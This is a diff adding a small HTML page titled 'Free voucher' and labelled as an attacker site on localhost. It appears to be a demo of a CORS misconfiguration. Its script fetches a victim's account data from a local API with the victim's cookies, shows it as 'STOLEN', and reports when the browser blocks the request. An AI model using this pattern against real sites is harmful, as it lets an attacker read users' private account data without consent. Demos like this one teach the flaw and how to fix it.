@@ -1,0 +1,26 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Free voucher</title>
+<style>
+  body { font-family: system-ui, sans-serif; max-width: 860px; margin: 40px auto; padding: 0 16px; }
+  pre { background: #fdecec; padding: 16px; font-size: 18px; white-space: pre-wrap; }
+</style>
+</head>
+<body>
+  <h1>Attacker website (localhost:4000)</h1>
+  <p id="target"></p>
+  <pre id="out">Trying to read the victim's account...</pre>
+<script>
+// ?port=3000 (vulnerable) or ?port=3001 (secure)
+const port = new URLSearchParams(location.search).get('port') === '3001' ? 3001 : 3000;
+const url = 'http://localhost:' + port + '/api/v2/me';
+document.getElementById('target').textContent = 'Requesting ' + url + ' with the victim\'s cookie';
+fetch(url, { credentials: 'include' })
+  .then((r) => r.json())
+  .then((d) => { document.getElementById('out').textContent = 'STOLEN: ' + JSON.stringify(d); })
+  .catch(() => { document.getElementById('out').textContent = 'BLOCKED by the browser: CORS does not allow this origin'; });
+</script>
+</body>
+</html>
